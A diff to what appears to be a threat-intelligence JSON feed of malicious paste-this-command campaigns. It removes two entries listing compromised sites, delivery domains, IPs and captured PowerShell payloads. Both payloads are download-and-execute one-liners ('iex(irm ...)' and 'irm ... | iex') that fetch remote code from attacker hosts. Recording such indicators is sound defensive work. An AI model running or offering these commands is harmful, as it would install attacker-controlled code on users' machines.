@@ -10800,44 +10800,5 @@
     ],
     "ReportId": "cmwwv1wul081m0omlm3tfl1hc",
     "ScannedAt": "2026-11-26T01:15:19.635000+00:00"
-  },
-  {
-    "UrlDomain": "www.slusaria.pl",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/27df94cce9da1af5"
-    ],
-    "IP": [
-      "116.202.130.125"
-    ],
-    "Related": [],
-    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmwwrflwh07q50omlekf5zm7a",
-    "ScannedAt": "2026-11-25T23:34:00.107000+00:00"
-  },
-  {
-    "UrlDomain": "www.streetculture.nu",
-    "DeliveryUrl": [
-      "browse-login.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "128.140.220.78"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-login.info/96598984d8229501",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'browse-login[.]info/96598984d8229501'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-login.info/96598984d8229501"
-    ],
-    "ReportId": "cmwwqyouc07dh0omlolqmo2dw",
-    "ScannedAt": "2026-11-25T23:20:50.781000+00:00"
   }
 ]
